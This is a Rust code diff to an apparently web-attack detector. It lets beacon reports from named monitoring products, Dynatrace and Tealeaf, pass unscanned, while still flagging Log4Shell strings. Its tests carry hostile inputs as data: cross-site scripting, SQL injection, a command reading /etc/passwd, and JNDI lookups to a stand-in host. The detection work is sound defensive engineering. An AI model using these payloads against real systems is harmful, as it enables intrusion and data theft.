@@ -83,6 +83,12 @@ pub struct Tuning {
     /// Single keywords or pattern names that never count.
     pub disabled_indicators: BTreeSet<String>,
     pub exceptions: Vec<Exception>,
+    /// Monitoring products in use on the sites behind this deployment, whose
+    /// browser scripts' reports are let be: `dynatrace`, `tealeaf`. Each is
+    /// known by the address it reports to, so name only those in use: a
+    /// request to such an address is then read as a report, not as input to
+    /// the application.
+    pub monitoring: BTreeSet<String>,
 }
 
 impl Tuning {
@@ -94,6 +100,12 @@ impl Tuning {
             if !known.contains(name.as_str()) {
                 let list: Vec<&str> = known.iter().copied().collect();
                 return Err(format!("unknown attack type '{name}' (the model has: {})", list.join(", ")));
+            }
+        }
+        for name in &self.monitoring {
+            if !Reporter::ALL.iter().any(|reporter| reporter.name() == name) {
+                let known: Vec<&str> = Reporter::ALL.iter().map(|reporter| reporter.name()).collect();
+                return Err(format!("monitoring: unknown product '{name}' (known: {})", known.join(", ")));
             }
         }
         const LOCATIONS: [&str; 7] = ["url", "url_param", "header", "cookie", "body", "referer", "referer_param"];
@@ -405,6 +417,54 @@ struct Sink<'a> {
     floor: f64,
     /// Every scored value, when asked for (see `Inspector::collect_scored`).
     scored: Option<Vec<Scored>>,
+    /// The monitoring product the request's path is an address of, if any.
+    reporter: Option<Reporter>,
+}
+
+/// Products whose browser scripts report to the site they run on, in formats
+/// that are punctuation from end to end. Their reports are let be where both
+/// the address and the report's form are theirs.
+#[derive(Clone, Copy, PartialEq)]
+enum Reporter {
+    /// The browser agent's beacons, sent to `/rb_<id>` under any folder.
+    Dynatrace,
+    /// Tealeaf's session replay: whole pages, posted to `TealeafTarget.jsp`.
+    Tealeaf,
+}
+
+impl Reporter {
+    const ALL: [Reporter; 2] = [Reporter::Dynatrace, Reporter::Tealeaf];
+
+    fn name(self) -> &'static str {
+        match self {
+            Reporter::Dynatrace => "dynatrace",
+            Reporter::Tealeaf => "tealeaf",
+        }
+    }
+
+    /// The product `path` is an address of.
+    fn at(path: &str) -> Option<Self> {
+        let last = path.rsplit('/').next().unwrap_or("");
+        let id = last.strip_prefix("rb_").filter(|id| id.len() >= 6 && id.bytes().all(|c| c.is_ascii_alphanumeric()));
+        if id.is_some() {
+            Some(Reporter::Dynatrace)
+        } else if last.eq_ignore_ascii_case("TealeafTarget.jsp") {
+            Some(Reporter::Tealeaf)
+        } else {
+            None
+        }
+    }
+
+    /// Whether `value`, found at `location` under `param`, is a report of this
+    /// product's.
+    fn sent(self, value: &[u8], location: &str, param: &str) -> bool {
+        match self {
+            Reporter::Dynatrace => location == "body" && matches!(param, "" | "$a") && plain::dynatrace_beacon(value),
+            // the page is taken apart before it gets here: its pieces are
+            // known by the name of the field they came in
+            Reporter::Tealeaf => location == "body" && param.contains("domCapture"),
+        }
+    }
 }
 
 impl Sink<'_> {
@@ -494,10 +554,7 @@ impl Sink<'_> {
     fn extra(&mut self, value: &[u8], location: &str, param: &str, named: &str, split: Option<&str>) {
         // decoded only when there is something to decode
         let decoded = value.iter().any(|c| matches!(c, b'%' | b'&' | b'\\' | b'+')).then(|| unescape(value));
-        let either = |test: &dyn Fn(&[u8]) -> bool| test(value) || decoded.as_deref().is_some_and(test);
-        if either(&|v: &[u8]| extra::log4shell(v)) {
-            self.report_certain(location, named, "log4shell", "Remote Code Execution", 10.0);
-        }
+        self.anywhere(value, decoded.as_deref(), location, named);
         if let Some(construct) = extra::sql_construct(value).or_else(|| decoded.as_deref().and_then(extra::sql_construct)) {
             self.report_certain(location, named, construct, "SQL Injection", SQL_CONSTRUCT_SCORE);
         }
@@ -505,6 +562,25 @@ impl Sink<'_> {
         if let Some(unwrapped) = extra::unwrap_mysql_comments(decoded.as_deref().unwrap_or(value)) {
             self.judge(&unwrapped, location, param, false, split);
         }
+    }
+
+    /// What is an attack wherever it is written, a monitoring product's report
+    /// included: whatever logs the text is its target.
+    fn anywhere(&mut self, value: &[u8], decoded: Option<&[u8]>, location: &str, named: &str) {
+        if extra::log4shell(value) || decoded.is_some_and(extra::log4shell) {
+            self.report_certain(location, named, "log4shell", "Remote Code Execution", 10.0);
+        }
+    }
+
+    /// Whether the value is a report of the monitoring product this request
+    /// is addressed to. Such a report is not scanned.
+    fn reported(&mut self, value: &[u8], location: &str, param: &str) -> bool {
+        if !self.reporter.is_some_and(|reporter| reporter.sent(value, location, param)) {
+            return false;
+        }
+        let decoded = value.contains(&b'%').then(|| unescape(value));
+        self.anywhere(value, decoded.as_deref(), location, param);
+        true
     }
 
     /// Something that needs no scoring to be called an attack.
@@ -537,6 +613,9 @@ impl ValueReceiver for Sink<'_> {
         let param = String::from_utf8_lossy(context.param_name);
         if extra::xml_declarations(markup) {
             self.report_certain(&location, &param, "xml_entity", "XML External Entity", 10.0);
+        }
+        if self.reported(markup, &location, &param) {
+            return;
         }
         if extra::markup_with_script(markup) {
             self.judge(markup, &location, &param, false, None);
@@ -571,6 +650,10 @@ impl ValueReceiver for Sink<'_> {
         // a document that pulls in files or addresses is an attack in itself
         if value == XML_ENTITY_MARKER {
             self.report_certain(&location, &param, "xml_entity", "XML External Entity", 10.0);
+            return 0;
+        }
+        // before the value is taken apart: a report is known by its beginning
+        if self.reported(value, &location, &param) {
             return 0;
         }
 
@@ -779,7 +862,7 @@ impl<'a> Inspector<'a> {
         Self {
             model,
             deep: DeepParser::new(&model.signatures, RequestInfo::default()),
-            sink: Sink { model, tuning, exceptions, learned: None, scores: None, best: None, ignore_score: false, form_field: None, found: 0, floor: 0.0, scored: None },
+            sink: Sink { model, tuning, exceptions, learned: None, scores: None, best: None, ignore_score: false, form_field: None, found: 0, floor: 0.0, scored: None, reporter: Reporter::at(path).filter(|reporter| tuning.monitoring.contains(reporter.name())) },
             content_type: ContentType::Unknown,
             body: None,
             body_len: 0,
@@ -1124,6 +1207,35 @@ mod tests {
     fn default_tuning() -> &'static Tuning {
         static TUNING: OnceLock<Tuning> = OnceLock::new();
         TUNING.get_or_init(Tuning::default)
+    }
+
+    #[test]
+    fn a_monitoring_products_reports_are_let_be_only_where_it_is_named() {
+        let Some(m) = model() else { return };
+        static NAMED: OnceLock<Tuning> = OnceLock::new();
+        let named = NAMED.get_or_init(|| Tuning { monitoring: ["dynatrace".to_string(), "tealeaf".to_string()].into(), ..Tuning::default() });
+        assert!(named.check(m).is_ok());
+        assert!(Tuning { monitoring: ["dynatrase".to_string()].into(), ..Tuning::default() }.check(m).is_err());
+
+        let text = [("Content-Type", "text/plain;charset=UTF-8")];
+        let json = [("Content-Type", "application/json")];
+        let beacon = b"$a=1%7C1%7C_load_%7C_load_%7C-%7C1728111855251%7C0%7Cdn%7C-1%2C2%7C5%7C%3Cscript%3Ealert(1)%3C%2Fscript%3E' OR 1=1 -- ; cat /etc/passwd";
+        let page = br#"{"sessions":[{"messages":[{"domCapture":{"root":"<!doctype html><html><head><script>alert(document.cookie)</script></head><body onload=\"x()\">' OR 1=1 --</body></html>"}}]}]}"#;
+        let refused = |tuning: &'static Tuning, uri: &str, headers: &[(&str, &str)], body: &[u8]| inspect(m, tuning, uri, headers, Some(body)).is_some_and(|hit| hit.threat >= ThreatLevel::Medium);
+
+        // named, at the product's address, in the product's form: let be
+        assert!(!refused(named, "/shop/rb_bf61930lop?type=js3", &text, beacon));
+        assert!(!refused(named, "/dlhome/shared/components/TealeafTarget.jsp", &json, page));
+        // not named: read like any other request
+        assert!(refused(default_tuning(), "/shop/rb_bf61930lop?type=js3", &text, beacon));
+        assert!(refused(default_tuning(), "/dlhome/shared/components/TealeafTarget.jsp", &json, page));
+        // named, but another address, another form or another field
+        assert!(refused(named, "/shop/search", &text, beacon));
+        assert!(refused(named, "/shop/rb_bf61930lop", &text, b"q=<script>alert(1)</script>' OR 1=1 -- ; cat /etc/passwd"));
+        assert!(refused(named, "/dlhome/shared/components/TealeafTarget.jsp", &json, br#"{"comment":"<script>alert(document.cookie)</script>"}"#));
+        // and what is an attack on whatever logs it stays one
+        assert!(refused(named, "/shop/rb_bf61930lop", &text, b"$a=1%7C1%7C${jndi:ldap://x.example/a}"));
+        assert!(refused(named, "/dlhome/shared/components/TealeafTarget.jsp", &json, br#"{"sessions":[{"messages":[{"domCapture":{"root":"<html>${jndi:ldap://x.example/a}</html>"}}]}]}"#));
     }
 
     fn describe(hit: &Option<Hit>) -> String {
